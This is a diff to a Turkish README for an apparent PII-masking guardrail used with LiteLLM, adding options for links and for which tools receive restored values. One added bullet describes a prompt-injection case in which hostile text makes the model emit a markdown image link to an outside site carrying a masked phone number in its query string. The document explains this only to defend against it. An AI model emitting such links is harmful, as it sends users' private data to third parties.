@@ -42,7 +42,8 @@ guardrails:
       mode: [pre_call, post_call]
       default_on: true
       model_path: models/berturk-v4
-      terms: ["Proje Atlas"]   # isteğe bağlı: labels, allow, terms, speech, instructions
+      terms: ["Proje Atlas"]
+      # isteğe bağlı: labels, allow, terms, speech, instructions, links, restore_tools
 ```
 
 - Sistem mesajları, araç çağrıları ve parça parça gelen (streaming) cevaplar desteklenir.
@@ -54,6 +55,13 @@ guardrails:
   biçiminde istek maskelenir ama cevap yer tutucularla döner.
 - Mesajların bütün metin alanları maskelenir (düşünme metni, araç girdisi, belge ve bilinmeyen alanlar
   dahil). Açık kalanlar yalnızca kimlikler, tür adları ve bağlantılardır.
+- Cevaptaki yabancı bağlantılara gerçek değer yazılmaz, yer tutucu kalır. Böylece kötü niyetli bir
+  metin, modele `![](https://site/?q=[TELEFON_1])` yazdırıp numarayı başka bir siteye gönderemez.
+  Kullanıcının kendi yazdığı bağlantılar, `tel:` ve `mailto:` geri yüklenir. Kendi sitenize
+  `links: ["firma.com.tr"]` ile izin verebilirsiniz.
+- Araç çağrılarına varsayılan olarak gerçek değerler yazılır. Web araması gibi dışarıya veri gönderen
+  araçlarınız varsa gerçek değeri görecekleri tek tek yazın: `restore_tools: ["randevu_olustur"]`.
+  `restore_tools: false` hiçbirine yazmaz.
 - Mesajlara bölünen numaralar da maskelenir: "Numaram 0532" / "123" / "45 67". LiteLLM her istekte
   bütün konuşmayı gönderdiği için ilk parça da gizlenir. HTTP servisinde ve `Session.mask` ile
   mesajlar tek tek gelir: numara sorulduğunda ya da duyurulduğunda ("TC'm 123") baştan itibaren,
